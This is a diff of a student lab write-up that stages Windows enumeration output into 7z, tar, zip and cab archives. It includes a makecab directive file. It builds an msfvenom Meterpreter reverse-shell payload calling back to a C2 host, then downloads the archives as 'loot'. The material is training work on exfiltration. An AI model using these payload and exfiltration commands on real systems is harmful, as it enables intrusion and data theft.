@@ -194,17 +194,43 @@ Compress-Archive -Path C:\temp\*.txt -DestinationPath C:\temp\enum_stage3.zip
 
 **makecab**
 
-```powershell
-makecab /D CabinetName1=enum_stage4.cab /D DiskDirectoryTemplate=C:\temp\ C:\temp\01_user_groups_privileges.txt C:\temp\enum_stage4.cab
+makecab cannot take multiple file arguments into command line in order to compress, so I made a directive file at C:\temp\cab.ddf containing files I wanted compressed with instructions
+
 ```
-<img width="1034" height="91" alt="image" src="https://github.com/user-attachments/assets/7b7b7afe-669d-4fe0-a08a-64505e323b7a" />
+.OPTION EXPLICIT
+.Set CabinetNameTemplate=enum_stage4.cab
+.Set DiskDirectoryTemplate=C:\temp
+.Set CompressionType=MSZIP
+.Set MaxDiskSize=0
+C:\temp\01_user_groups_privileges.txt
+C:\temp\02_running_processes.txt
+C:\temp\03_network_connections.txt
+C:\temp\04_running_services.txt
+C:\temp\05_local_users.txt
+C:\temp\06_local_groups.txt
+C:\temp\07_administrators.txt
+C:\temp\08_network_configuration.txt
+C:\temp\09_firewall_policies.txt
+C:\temp\10_arp_table.txt
+C:\temp\11_smb_sessions.txt
+C:\temp\12_system_information.txt
+```
+
+Then I ran this command in order to compress
+
+```powershell
+makecab /F C:\temp\cab.ddf
+```
+
+<img width="528" height="158" alt="image" src="https://github.com/user-attachments/assets/49ef89ca-5543-4c31-8293-eba94f203886" />
 
 Confirm all four archives exist in `C:\temp\`.
 
 ```powershell
 dir C:\temp\*.7z, C:\temp\*.tar.gz, C:\temp\*.zip, C:\temp\*.cab
 ```
-<img width="699" height="230" alt="image" src="https://github.com/user-attachments/assets/9f89f375-b2a3-44ec-bd06-20a463d4fd2b" />
+
+<img width="652" height="202" alt="image" src="https://github.com/user-attachments/assets/715624b7-1017-4b5d-b2b0-d6c27a584145" />
 
 ---
 
@@ -218,6 +244,7 @@ Generate a Meterpreter payload for the Windows VM on a non-default port (not 444
 msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.37 LPORT=8443 -f exe -o /tmp/payload.exe
 ```
 <img width="617" height="214" alt="image" src="https://github.com/user-attachments/assets/05c9ac7c-79ca-4352-84c1-ecddbab6fc64" />
+
 Start the listener on the Kali/C2 server.
 
 ```bash
@@ -245,14 +272,16 @@ meterpreter > download C:\\temp\\archive2.tar /home/champuser/loot/
 meterpreter > download C:\\temp\\archive3.zip /home/champuser/loot/
 meterpreter > download C:\\temp\\archive4.cab /home/champuser/loot/
 ```
-<img width="813" height="222" alt="image" src="https://github.com/user-attachments/assets/ba6dfa16-7ee2-4e90-9665-49086c2fa858" />
+<img width="813" height="287" alt="image" src="https://github.com/user-attachments/assets/c6f39811-8215-42b7-945d-a7797571d977" />
+
+> Updated screenshot with correctly download cab file after realizing I needed to do more work to get all 12 files into a compression
 
 Verify each file transferred completely and check sizes on the Kali side.
 
 ```bash
-ls -la /root/loot/
+ls -la /home/champuser/loot/
 ```
-<img width="574" height="224" alt="image" src="https://github.com/user-attachments/assets/ed55223c-bad1-4aff-8c96-7a66a0d0d379" />
+<img width="603" height="206" alt="image" src="https://github.com/user-attachments/assets/69165a36-c5ab-4a37-ab86-a5278376bbd4" />
 
 ---
 
@@ -266,29 +295,31 @@ tar -xvf /home/champuser/loot/enum_stage2.tar -C /home/champuser/loot/extracted_
 unzip /home/champuser/loot/enum_stage3.zip -d /home/champuser/loot/extracted_zip/
 cabextract /home/champuser/loot/enum_stage4.cab -d /home/champuser/loot/extracted_cab/
 ```
-<img width="XXX" height="XXX" alt="decompression commands running" src="" />
 
 Open one file from each decompressed archive and verify contents match the original output.
 
 ```bash
-cat /root/loot/extracted1/<file>
-cat /root/loot/extracted2/<file>
-cat /root/loot/extracted3/<file>
-cat /root/loot/extracted4/<file>
+cat /home/champuser/loot/extracted1/<file>
+cat /home/champuser/loot/extracted2/<file>
+cat /home/champuser/loot/extracted3/<file>
+cat /home/champuser/loot/extracted4/<file>
 ```
-<img width="XXX" height="XXX" alt="verified file contents match original" src="" />
 
 > Note: This section also requires a **video** submission showing each decompression command running, the extracted files, and one file from each archive opened and readable. Link it here.
 
-**Video link:** `[insert link]`
+[Video Of Decompression](https://drive.google.com/file/d/1D5PB4mVgNFujQ4h2DRVEDokhT9hYnmAK/view?usp=sharing)
 
 ### Questions to Answer
 
 **Which archive format produced the smallest file?**
-[Answer with file size comparison]
+The smallest was 7z, followed by cab, tar, and regular zip
+
+<img width="305" height="72" alt="image" src="https://github.com/user-attachments/assets/b8f62afa-62aa-424b-9afe-b0e69da8f1ac" />
+
 
 **Which compression tool was easiest to use?**
-[Answer]
+
+Definitely not makecab, I had to go back and redo that section because I hadn't realized I needed a ddf file to get more than one compressed from command line.
 
 ---
 
